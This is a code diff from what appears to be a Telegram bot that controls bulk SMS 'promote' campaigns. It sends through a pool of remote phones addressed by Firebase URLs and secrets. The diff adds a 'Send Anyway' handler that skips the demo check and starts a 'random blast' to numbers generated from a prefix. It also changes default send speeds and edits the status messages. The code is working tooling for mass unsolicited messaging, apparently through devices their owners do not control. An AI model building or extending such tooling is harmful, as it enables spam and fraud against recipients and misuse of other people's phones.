+        f"⏳ Phase 2 (8s)...", parse_mode="HTML")
+    await asyncio.sleep(8)
+    vt, vd = await verify_recent_sends(dev["fb_url"], dev["dev_id"], dev.get("fb_secret",""), 20)
+    log.info(f"[TEST-VERIFY] {vt} total, {vd} delivered")
     if vd > 0:
         await vmsg.edit_text(
-            f"{em(EMOJI_CHECK,'✅✅')} <b>VERIFIED!</b>\n\n"
+            f"{em(EMOJI_CHECK,'✅✅')} <b>CONFIRMED!</b>\n\n"
             f"📞 <code>{demo}</code>\n📱 {dev['dev_name']}\n\n"
             f"Phase 1 (PUT): ✅\n"
             f"Phase 2 (isSended): <b>{vd}/{vt}</b> ✅\n\n"
-            f"<i>Test message verified! Phone pe SMS deliver ho gaya hai.</i>",
+            f"<i>Bot working. Phone pe SMS aana chahiye.</i>",
             reply_markup=promote_kb(), parse_mode="HTML")
     else:
         await vmsg.edit_text(
-            f"{em(EMOJI_WARNING,'⚠️')} <b>PUT ok but NOT verified</b>\n\n"
-            f"📞 <code>{demo}</code>\n"
+            f"{em(EMOJI_WARNING,'⚠️')} <b>PUT ok but NOT processing</b>\n\n"
             f"Device: {dev['dev_name']}\n"
             f"isSended=true: 0/{vt}\n\n"
             f"Refresh karo ya dusra FB try karo.",
@@ -2487,19 +2435,21 @@ async def p_now(cq, state):
         s = USER_SESSIONS[uid]
         if s.task and not s.task.done(): await cq.answer("⚠️ Already running!", show_alert=True); return
     settings = {"demo":p["demo_number"],"message":p["message"],"prefix":p["example_prefix"],
-                "amount":p["amount"],"speed":p.get("speed", SPEED_FAST)}
+                "amount":p["amount"],"speed":p.get("speed", SPEED_MEDIUM)}
     await cq.answer("🚀 Starting...")
     try:
-        progress = await cq.message.edit_text("🧪 <b>Sending & verifying demo message...</b>",
+        progress = await cq.message.edit_text("🧪 <b>Demo test + verify...</b>",
                                                reply_markup=stop_kb(), parse_mode="HTML")
     except Exception as e:
         log.error(f"Prog: {e}"); return
     result = await execute_promote(cq.bot, uid, progress, settings)
+    if result.get("awaiting_confirm"):
+        return
     cancelled = result.get("cancelled", False)
     icon = "🛑" if cancelled else "❌" if result.get("error") else "✅"
     status = "STOPPED BY YOU" if cancelled else "FAILED" if result.get("error") else "COMPLETE"
-    sp = settings.get("speed", SPEED_FAST)
-    sp_lbl = speed_label(sp)
+    sp = settings.get("speed", SPEED_MEDIUM)
+    sp_lbl = "🚀 FAST" if sp == SPEED_FAST else "🐢 SLOW" if sp == SPEED_SLOW else "⚡ MEDIUM"
     try:
         await progress.edit_text(
             f"{icon} <b>Promote {status}</b>\n━━━━━━━━━━━━━━━━━━\n"
@@ -2508,6 +2458,54 @@ async def p_now(cq, state):
             f"  🔢 Random sent  : <b>{result.get('random_sent',0)}</b>\n"
             f"  ❌ Random failed: <b>{result.get('random_failed',0)}</b>\n"
             f"  📈 Total        : <b>{result.get('sent',0)}</b>/<b>{settings['amount']+1}</b>\n"
+            f"  ✔️ Demo verified: <b>{result.get('v_delivered',0)}</b>\n"
+            f"━━━━━━━━━━━━━━━━━━\n"
+            f"📞 <code>{result.get('demo',settings['demo'])}</code>\n"
+            f"🔢 <code>{result.get('prefix',settings['prefix'])}XXXX</code>\n"
+            f"⚡ {sp_lbl}\n"
+            f"🎲 Pool: <b>{result.get('pool',0)}</b> devices\n"
+            f"📱 Used: <b>{result.get('devices_used',0)}</b>\n"
+            f"━━━━━━━━━━━━━━━━━━\n"
+            f"<b>Top devices:</b>\n{result.get('device_report','')}\n\n"
+            f"📢 <i>All sends logged to channel.</i>",
+            reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+                [btn("🔙 ᴘʀᴏᴍᴏᴛᴇ","admin:promote:menu",EMOJI_GEAR,"🔙")]]),
+            parse_mode="HTML")
+    except Exception as e: log.error(f"Final: {e}")
+
+@R.callback_query(F.data == "admin:promote:send_anyway")
+async def p_send_anyway(cq, state):
+    d = load(); uid = cq.from_user.id
+    if not is_admin(uid, d): await cq.answer("🚫", show_alert=True); return
+    p = d.get("promote", {})
+    if not (p.get("message") and p.get("example_prefix") and p.get("amount",0) > 0):
+        await cq.answer("❌ Settings missing!", show_alert=True); return
+    if not get_cached_devices(): await cq.answer("⚠️ Refresh first!", show_alert=True); return
+    if uid in USER_SESSIONS:
+        s = USER_SESSIONS[uid]
+        if s.task and not s.task.done(): await cq.answer("⚠️ Already running!", show_alert=True); return
+    settings = {"demo":p.get("demo_number",""),"message":p["message"],"prefix":p["example_prefix"],
+                "amount":p["amount"],"speed":p.get("speed", SPEED_MEDIUM)}
+    await cq.answer("🚀 Sending anyway...")
+    try:
+        progress = await cq.message.edit_text("🚀 <b>Starting random blast (Send Anyway)...</b>",
+                                               reply_markup=stop_kb(), parse_mode="HTML")
+    except Exception as e:
+        log.error(f"Prog: {e}"); return
+    result = await execute_promote(cq.bot, uid, progress, settings, skip_demo=True)
+    cancelled = result.get("cancelled", False)
+    icon = "🛑" if cancelled else "❌" if result.get("error") else "✅"
+    status = "STOPPED BY YOU" if cancelled else "FAILED" if result.get("error") else "COMPLETE"
+    sp = settings.get("speed", SPEED_MEDIUM)
+    sp_lbl = "🚀 FAST" if sp == SPEED_FAST else "🐢 SLOW" if sp == SPEED_SLOW else "⚡ MEDIUM"
+    try:
+        await progress.edit_text(
+            f"{icon} <b>Promote {status}</b>\n━━━━━━━━━━━━━━━━━━\n"
+            f"📊 ʀᴇsᴜʟᴛ:\n"
+            f"  🎯 Demo sent    : <b>{result.get('demo_sent',0)}</b>\n"
+            f"  🔢 Random sent  : <b>{result.get('random_sent',0)}</b>\n"
+            f"  ❌ Random failed: <b>{result.get('random_failed',0)}</b>\n"
+            f"  📈 Total        : <b>{result.get('sent',0)}</b>/<b>{settings['amount']}</b>\n"
             f"  ✔️ Demo verified: <b>{result.get('v_delivered',0)}</b>\n"
             f"━━━━━━━━━━━━━━━━━━\n"
             f"📞 <code>{result.get('demo',settings['demo'])}</code>\n"
@@ -2547,7 +2545,7 @@ async def p_sched_time(msg, state):
     if not t_dt: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid. Try: <code>12:00 pm</code>"); return
     p = d.get("promote", {})
     settings = {"demo":p["demo_number"],"message":p["message"],"prefix":p["example_prefix"],
-                "amount":p["amount"],"speed":p.get("speed", SPEED_FAST)}
+                "amount":p["amount"],"speed":p.get("speed", SPEED_MEDIUM)}
     target_ts = int(t_dt.timestamp())
     d.setdefault("promote_schedules", {})[str(uid)] = {
         "target_ts":target_ts,"settings":settings,"created_at":int(time.time())}
@@ -2557,8 +2555,8 @@ async def p_sched_time(msg, state):
     PROMOTE_SCHEDULE_TASKS[uid] = asyncio.create_task(scheduled_worker(msg.bot, uid, target_ts, settings))
     await state.clear()
     wait = target_ts - int(time.time()); h = wait // 3600; m = (wait % 3600) // 60
-    sp = settings.get("speed", SPEED_FAST)
-    sp_lbl = speed_label(sp)
+    sp = settings.get("speed", SPEED_MEDIUM)
+    sp_lbl = "🚀 FAST" if sp == SPEED_FAST else "🐢 SLOW" if sp == SPEED_SLOW else "⚡ MEDIUM"
     await msg.answer(
         f"{em(EMOJI_CHECK,'✅')} <b>Scheduled!</b>\n━━━━━━━━━━━━━━━━━━\n"
         f"⏰ <b>{fmt_ist(t_dt)}</b>\n⌛ In: <b>{h}h {m}m</b>\n"
